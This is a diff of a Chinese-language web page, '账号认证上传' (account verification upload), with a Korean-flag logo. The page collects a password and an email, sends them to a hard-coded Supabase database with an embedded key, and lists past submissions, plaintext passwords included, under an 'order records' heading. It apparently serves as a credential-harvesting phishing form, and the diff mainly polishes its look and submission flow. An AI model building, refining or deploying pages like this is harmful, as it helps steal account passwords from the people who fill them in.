@@ -3,239 +3,260 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>账号认证提交</title>
+<title>账号认证上传</title>
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
 
-  html, body { height: 100%; }
+  html, body { min-height: 100%; }
 
   body {
     font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Hiragino Sans GB", "Microsoft YaHei", "Helvetica Neue", sans-serif;
-    background: #e0e0e0;
+    background: #edf3f0;
+    color: #1f2925;
     -webkit-font-smoothing: antialiased;
-    font-stretch: condensed;
-    color: #1a1a1a;
+    padding: 14px;
   }
 
-  /* 手机白色面板：桌面端居中显示，两侧露出灰色背景，与截图一致 */
   .page {
-    max-width: 422px;
+    width: 100%;
+    max-width: 430px;
+    min-height: calc(100vh - 28px);
     margin: 0 auto;
-    min-height: 100vh;
+    padding: 34px 26px 38px;
     background: #ffffff;
-    padding: 46px 28px 48px;
+    border-radius: 28px;
+    box-shadow: 0 18px 55px rgba(35, 61, 50, .10);
   }
 
-  /* ===== 表单区 ===== */
-  .field { margin-bottom: 18px; }
+  .logo {
+    width: 96px;
+    height: 96px;
+    margin: 0 auto 22px;
+    border-radius: 50%;
+    background: #e1f2ea;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    overflow: hidden;
+  }
+
+  .logo img {
+    width: 64px;
+    height: 43px;
+    object-fit: cover;
+    border-radius: 5px;
+    box-shadow: 0 2px 8px rgba(0, 0, 0, .14);
+    transform: scale(1.08);
+  }
+
+  .title {
+    text-align: center;
+    font-size: 30px;
+    line-height: 1.25;
+    font-weight: 800;
+    letter-spacing: 1px;
+    color: #111815;
+  }
+
+  .subtitle {
+    margin: 15px 0 34px;
+    text-align: center;
+    font-size: 17px;
+    line-height: 1.75;
+    color: #7b8580;
+  }
+
+  .field { margin-bottom: 20px; }
 
   .field label {
     display: block;
-    font-size: 17px;
-    font-weight: 600;
+    margin: 0 0 12px 2px;
+    font-size: 18px;
     line-height: 1.2;
-    color: #1c1c1c;
-    margin-bottom: 12px;
-    letter-spacing: 0.5px;
-    transform: scaleX(.86);
-    transform-origin: left center;
+    font-weight: 650;
+    color: #4b5550;
   }
 
   .field input {
     width: 100%;
-    height: 42px;
-    padding: 0 15px;
-    font-size: 14.5px;
-    font-stretch: condensed;
-    color: #111;
-    background: #fff;
-    border: 1px solid #e6e6e6;
-    border-radius: 10px;
+    height: 58px;
+    padding: 0 18px;
+    font-size: 16px;
+    color: #111815;
+    background: #fdfefe;
+    border: 1.5px solid #e4e9e6;
+    border-radius: 16px;
     outline: none;
-    transition: border-color .15s ease, box-shadow .15s ease;
+    transition: border-color .15s ease, box-shadow .15s ease, background .15s ease;
   }
 
-  .field input::placeholder { color: #bbb; }
-
   .field input:focus {
-    border-color: #21a969;
-    box-shadow: 0 0 0 3px rgba(33, 169, 105, .14);
+    background: #ffffff;
+    border-color: #75a98f;
+    box-shadow: 0 0 0 4px rgba(83, 151, 120, .12);
   }
 
   .field input.invalid {
     border-color: #e0524d;
-    box-shadow: 0 0 0 3px rgba(224, 82, 77, .12);
+    box-shadow: 0 0 0 4px rgba(224, 82, 77, .12);
   }
 
   .submit-btn {
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    gap: 9px;
     width: 100%;
-    height: 53px;
+    height: 60px;
+    margin-top: 34px;
     border: none;
-    border-radius: 13px;
-    background: #21a969;
-    color: #fff;
-    cursor: pointer;
-    transition: transform .12s ease, background .2s ease, opacity .2s ease;
+    border-radius: 16px;
+    background: #b9c5be;
+    color: #ffffff;
+    font-size: 20px;
+    font-weight: 700;
+    letter-spacing: 6px;
+    text-indent: 6px;
+    cursor: not-allowed;
+    transition: background .2s ease, box-shadow .2s ease, transform .12s ease, opacity .2s ease;
   }
 
-  .btn-text {
-    display: inline-block;
-    font-size: 18px;
-    font-weight: 500;
-    letter-spacing: 4px;
-    text-indent: 4px; /* 抵消字间距，保证视觉居中 */
-    transform: scaleX(.86);
-    transform-origin: center center;
+  .submit-btn.is-ready {
+    background: #6fa58b;
+    cursor: pointer;
+    box-shadow: 0 10px 22px rgba(83, 151, 120, .22);
+  }
+
+  .submit-btn.is-ready:active { transform: scale(.985); }
+
+  .submit-btn.is-loading {
+    background: #8fb3a2;
+    cursor: wait;
+  }
+
+  .submit-btn.is-success {
+    background: #8fa39a;
+    cursor: default;
+  }
+
+  .submit-btn.is-error {
+    background: #dc2626;
+    cursor: pointer;
   }
 
   .btn-spinner {
-    width: 16px; height: 16px; flex: none;
+    display: inline-block;
+    width: 17px;
+    height: 17px;
+    margin-right: 10px;
+    vertical-align: -3px;
     border: 2px solid rgba(255, 255, 255, .35);
-    border-top-color: #fff;
+    border-top-color: #ffffff;
     border-radius: 50%;
     animation: btn-spin .7s linear infinite;
   }
+
   .btn-spinner[hidden] { display: none; }
-  .btn-check { display: inline-flex; align-items: center; justify-content: center; flex: none; }
+
+  .btn-check {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    margin-right: 8px;
+    vertical-align: -3px;
+  }
+
   .btn-check[hidden] { display: none; }
-  .btn-check svg { width: 18px; height: 18px; }
+  .btn-check svg { width: 19px; height: 19px; }
+
   @keyframes btn-spin { to { transform: rotate(360deg); } }
 
-  .submit-btn:active { transform: scale(.985); }
-  .submit-btn:disabled { cursor: default; }
-  .submit-btn.is-success { background: #9ca3af; opacity: 1; }
-  .submit-btn.is-error { background: #dc2626; }
-
-  /* ===== 订单记录区 ===== */
-  .record-wrap[hidden] { display: none; }
-
-  .record-title {
-    margin: 44px 0 17px;
-    font-size: 20px;
-    font-weight: 700;
-    color: #111;
-    letter-spacing: 1px;
-    transform: scaleX(.86);
-    transform-origin: left center;
+  .divider {
+    height: 1px;
+    margin: 34px 0 24px;
+    background: #e8edea;
   }
 
-  /* 截图中卡片比输入框略宽，向两侧外扩 */
-  .record-card {
-    margin: 0 -22px;
-    padding: 12px 30px;
-    background: #fff;
-    border: 1px solid #ededed;
-    border-radius: 16px;
+  .orders-title {
+    margin: 0 0 16px;
+    font-size: 24px;
+    line-height: 1.25;
+    font-weight: 800;
+    color: #111815;
   }
 
-  .history-wrap {
-    margin-top: 28px;
-  }
-
-  .history-title {
-    margin: 0 0 17px;
-    font-size: 20px;
-    font-weight: 700;
-    color: #111;
-    letter-spacing: 1px;
-    transform: scaleX(.86);
-    transform-origin: left center;
-  }
-
-  .history-card {
-    margin: 0 -22px;
-    padding: 8px 30px;
-    background: #fff;
-    border: 1px solid #ededed;
-    border-radius: 16px;
-  }
-
-  .history-item {
-    padding: 12px 0;
-    border-bottom: 1px solid #ececec;
-  }
-
-  .history-item:last-child {
-    border-bottom: none;
-  }
-
-  .history-item .history-meta {
-    display: flex;
-    justify-content: space-between;
-    gap: 12px;
-    margin-bottom: 6px;
-    font-size: 13px;
-    color: #777;
-  }
-
-  .history-item .history-email,
-  .history-item .history-password {
-    display: block;
-    font-size: 14px;
-    line-height: 1.45;
-    color: #222;
-    word-break: break-all;
-  }
-
-  .history-item .history-password {
-    color: #555;
-  }
-
-  .history-empty {
-    padding: 18px 0;
+  .order-empty {
+    padding: 30px 0 18px;
     text-align: center;
-    font-size: 14px;
-    color: #999;
+    font-size: 17px;
+    color: #8a948f;
   }
 
-  .rec-line {
+  .order-list {
+    display: grid;
+    gap: 12px;
+  }
+
+  .order-card {
+    padding: 14px 16px;
+    background: #fbfdfc;
+    border: 1px solid #e9eeeb;
+    border-radius: 16px;
+  }
+
+  .order-row {
     display: flex;
     justify-content: space-between;
-    align-items: center;
-    padding: 10px 0;
-    font-size: 15px;
-    line-height: 1.2;
-    border-bottom: 1px solid #ececec;
+    align-items: flex-start;
+    gap: 14px;
+    padding: 7px 0;
+    font-size: 14.5px;
+    line-height: 1.45;
   }
 
-  .rec-line .k {
-    color: #222;
-    font-weight: 500;
-    letter-spacing: .5px;
-    transform: scaleX(.86);
-    transform-origin: left center;
+  .order-row .k {
+    flex: none;
+    color: #7a8580;
   }
 
-  .rec-line .v {
-    color: #111;
+  .order-row .v {
+    min-width: 0;
+    color: #1f2925;
     font-weight: 600;
-    max-width: 62%;
     text-align: right;
     word-break: break-all;
-    transform: scaleX(.86);
-    transform-origin: right center;
   }
 
-  /* ===== 小屏适配 ===== */
+  .order-time {
+    margin-top: 5px;
+    text-align: right;
+    font-size: 12.5px;
+    color: #9aa49f;
+  }
+
   @media (max-width: 380px) {
-    .page { padding: 30px 22px 40px; }
-    .field { margin-bottom: 18px; }
-    .field label { font-size: 16px; margin-bottom: 11px; }
-    .field input { height: 42px; font-size: 14px; }
-    .submit-btn { height: 51px; }
-    .btn-text { font-size: 17px; }
-    .record-title { font-size: 19px; margin: 38px 0 15px; }
-    .record-card { margin: 0 -16px; padding: 10px 20px; }
-    .rec-line { font-size: 14px; padding: 9px 0; }
+    body { padding: 0; }
+
+    .page {
+      min-height: 100vh;
+      padding: 30px 20px 36px;
+      border-radius: 0;
+      box-shadow: none;
+    }
+
+    .title { font-size: 27px; }
+    .subtitle { font-size: 16px; margin-bottom: 30px; }
+    .field input { height: 55px; }
+    .submit-btn { height: 57px; }
+    .orders-title { font-size: 22px; }
   }
 </style>
 </head>
 <body>
   <main class="page">
+    <div class="logo">
+      <img src="assets/korea-flag.jpg" alt="韩国国旗">
+    </div>
+
+    <h1 class="title">账号认证上传</h1>
+    <p class="subtitle">提交成功后数据会发送后台等待处理</p>
+
     <form id="authForm" novalidate>
       <div class="field">
         <label for="password">密码</label>
@@ -247,7 +268,7 @@
         <input id="email" type="text" autocomplete="off">
       </div>
 
-      <button type="submit" class="submit-btn" id="submitBtn">
+      <button type="submit" class="submit-btn" id="submitBtn" disabled>
         <span class="btn-spinner" id="btnSpinner" hidden></span>
         <span class="btn-check" id="btnCheck" hidden>
           <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
@@ -256,36 +277,17 @@
       </button>
     </form>
 
-    <div class="record-wrap" id="recordWrap" hidden>
-      <h2 class="record-title">订单记录</h2>
+    <div class="divider"></div>
 
-      <section class="record-card">
-        <div class="rec-line">
-          <span class="k">密码</span>
-          <span class="v" id="recPwd">-</span>
-        </div>
-        <div class="rec-line">
-          <span class="k">邮箱</span>
-          <span class="v" id="recEmail">-</span>
-        </div>
-        <div class="rec-line">
-          <span class="k">时间</span>
-          <span class="v" id="recTime">-</span>
-        </div>
-      </section>
-    </div>
-
-    <div class="history-wrap" id="historyWrap" hidden>
-      <h2 class="history-title">本地提交记录</h2>
-      <section class="history-card">
-        <div id="historyList"></div>
-      </section>
-    </div>
+    <section class="orders">
+      <h2 class="orders-title">订单记录</h2>
+      <div class="order-empty" id="orderEmpty">暂无订单记录</div>
+      <div class="order-list" id="orderList"></div>
+    </section>
   </main>
 
   <script>
     (function () {
-      // ===== Supabase 配置：使用原生 fetch 直连 REST，避免 Safari 加载第三方 SDK 失败 =====
       var SUPABASE_URL = 'https://fkerpglcsaiukcxxmvtu.supabase.co';
       var SUPABASE_ANON_KEY = 'sb_publishable_7lq0AJ448RD1TSE2uWzN5A_7CHbq4Kd';
       var RECORDS_API = SUPABASE_URL.replace(/\/+$/, '') + '/rest/v1/records';
@@ -303,13 +305,10 @@
       var btnText = document.getElementById('btnText');
       var btnSpinner = document.getElementById('btnSpinner');
       var btnCheck = document.getElementById('btnCheck');
+      var orderEmpty = document.getElementById('orderEmpty');
+      var orderList = document.getElementById('orderList');
       var btnResetTimer = null;
-      var recordWrap = document.getElementById('recordWrap');
-      var recPwd = document.getElementById('recPwd');
-      var recEmail = document.getElementById('recEmail');
-      var recTime = document.getElementById('recTime');
-      var historyWrap = document.getElementById('historyWrap');
-      var historyList = document.getElementById('historyList');
+
       var HISTORY_KEY = 'auth_submit_history_v1';
       var HISTORY_LIMIT = 30;
 
@@ -350,19 +349,20 @@
 
       function renderHistory() {
         var list = readHistory();
+
         if (!list.length) {
-          historyWrap.hidden = true;
-          historyList.innerHTML = '';
+          orderEmpty.hidden = false;
+          orderList.innerHTML = '';
           return;
         }
 
-        historyWrap.hidden = false;
-        historyList.innerHTML = list.map(function (item) {
-          return '<div class="history-item">' +
-            '<div class="history-meta"><span>' + escapeHtml(item.time) + '</span><span>已提交</span></div>' +
-            '<span class="history-email">邮箱：' + escapeHtml(item.email) + '</span>' +
-            '<span class="history-password">密码：' + escapeHtml(item.password) + '</span>' +
-            '</div>';
+        orderEmpty.hidden = true;
+        orderList.innerHTML = list.map(function (item) {
+          return '<article class="order-card">' +
+            '<div class="order-row"><span class="k">密码</span><span class="v">' + escapeHtml(item.password) + '</span></div>' +
+            '<div class="order-row"><span class="k">邮箱</span><span class="v">' + escapeHtml(item.email) + '</span></div>' +
+            '<div class="order-time">' + escapeHtml(item.time) + '</div>' +
+            '</article>';
         }).join('');
       }
 
@@ -373,41 +373,53 @@
         renderHistory();
       }
 
-      // 输入时清除错误红框
+      function updateSubmitReady() {
+        var ready = !!(pwdInput.value.trim() && emailInput.value.trim());
+        if (!submitBtn.classList.contains('is-loading') &&
+            !submitBtn.classList.contains('is-success') &&
+            !submitBtn.classList.contains('is-error')) {
+          submitBtn.disabled = !ready;
+          submitBtn.classList.toggle('is-ready', ready);
+        }
+      }
+
       [pwdInput, emailInput].forEach(function (el) {
-        el.addEventListener('input', function () { el.classList.remove('invalid'); });
+        el.addEventListener('input', function () {
+          el.classList.remove('invalid');
+          updateSubmitReady();
+        });
       });
 
-      // 按钮状态：idle 提交 / loading 连接后台服务器中 / success 连接成功 / error 失败
       function setBtnState(state, msg) {
-        submitBtn.classList.remove('is-loading', 'is-success', 'is-error');
+        submitBtn.classList.remove('is-ready', 'is-loading', 'is-success', 'is-error');
+
         if (state === 'loading') {
           submitBtn.disabled = true;
           submitBtn.classList.add('is-loading');
           btnSpinner.hidden = false;
           btnCheck.hidden = true;
-          btnText.textContent = '连接后台服务器中…';
+          btnText.textContent = '提交中';
         } else if (state === 'success') {
           submitBtn.disabled = true;
           submitBtn.classList.add('is-success');
           btnSpinner.hidden = true;
           btnCheck.hidden = false;
-          btnText.textContent = '已提交，等待管理员答复';
+          btnText.textContent = '已提交';
         } else if (state === 'error') {
-          submitBtn.disabled = true;
+          submitBtn.disabled = false;
           submitBtn.classList.add('is-error');
           btnSpinner.hidden = true;
           btnCheck.hidden = true;
-          btnText.textContent = msg || '连接失败，请重试';
+          btnText.textContent = msg || '连接失败请重试';
         } else {
-          submitBtn.disabled = false;
+          submitBtn.disabled = !(pwdInput.value.trim() && emailInput.value.trim());
+          submitBtn.classList.toggle('is-ready', !submitBtn.disabled);
           btnSpinner.hidden = true;
           btnCheck.hidden = true;
           btnText.textContent = '提交';
         }
       }
 
-      // 连接 Supabase 云端并插入一条提交记录（跨设备、跨距离均可接收）
       function connectAndSubmit(payload) {
         if (!supabaseReady()) return Promise.reject(new Error('当前浏览器不支持网络请求'));
 
@@ -432,6 +444,7 @@
         }).then(function (response) {
           clearTimeout(timeoutId);
           if (response.status === 201 || response.ok) return response;
+
           return response.text().catch(function () { return ''; }).then(function (text) {
             var message = 'HTTP ' + response.status;
             try {
@@ -447,13 +460,14 @@
         }).catch(function (err) {
           clearTimeout(timeoutId);
           if (err && err.name === 'AbortError') {
-            throw new Error('请求超时，请切换网络后重试');
+            throw new Error('请求超时请切换网络后重试');
           }
           throw err;
         });
       }
 
       renderHistory();
+      updateSubmitReady();
 
       form.addEventListener('submit', function (e) {
         e.preventDefault();
@@ -465,8 +479,14 @@
         pwdInput.classList.remove('invalid');
         emailInput.classList.remove('invalid');
 
-        if (!pwd) { pwdInput.classList.add('invalid'); valid = false; }
-        if (!email) { emailInput.classList.add('invalid'); valid = false; }
+        if (!pwd) {
+          pwdInput.classList.add('invalid');
+          valid = false;
+        }
+        if (!email) {
+          emailInput.classList.add('invalid');
+          valid = false;
+        }
 
         if (!valid) {
           (pwd ? emailInput : pwdInput).focus();
@@ -476,7 +496,7 @@
         clearTimeout(btnResetTimer);
 
         if (!supabaseReady()) {
-          setBtnState('error', '请先配置 Supabase');
+          setBtnState('error', '请先配置后台');
           btnResetTimer = setTimeout(function () { setBtnState('idle'); }, 1800);
           return;
         }
@@ -484,30 +504,36 @@
         setBtnState('loading');
 
         connectAndSubmit({ password: pwd, email: email }).then(function () {
-          // 云端写入成功：在本页显示本次提交的订单记录
           var timeText = nowText();
-          recordWrap.hidden = false;
-          recPwd.textContent = pwd;
-          recEmail.textContent = email;
-          recTime.textContent = timeText;
           saveHistory({ email: email, password: pwd, time: timeText });
-          recordWrap.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
-
           setBtnState('success');
+
+          pwdInput.value = '';
+          emailInput.value = '';
+
+          setTimeout(function () {
+            document.querySelector('.orders').scrollIntoView({ behavior: 'smooth', block: 'start' });
+          }, 250);
+
+          btnResetTimer = setTimeout(function () {
+            setBtnState('idle');
+          }, 1800);
         }).catch(function (err) {
           console.error('提交失败', err);
-          var msg = '连接失败，请重试';
+          var msg = '连接失败请重试';
+
           if (err && err.message) {
             if (err.message.indexOf('Failed to fetch') !== -1 || err.message.indexOf('NetworkError') !== -1) {
-              msg = '网络连接失败，请切换 Wi-Fi/流量';
+              msg = '网络连接失败请切换网络';
             } else if (err.message.indexOf('请求超时') !== -1) {
-              msg = '请求超时，请重试';
+              msg = '请求超时请重试';
             } else if (err.status === 42501) {
               msg = '数据库权限未生效';
             } else {
               msg = err.message.slice(0, 24) || msg;
             }
           }
+
           setBtnState('error', msg);
           btnResetTimer = setTimeout(function () { setBtnState('idle'); }, 2600);
         });
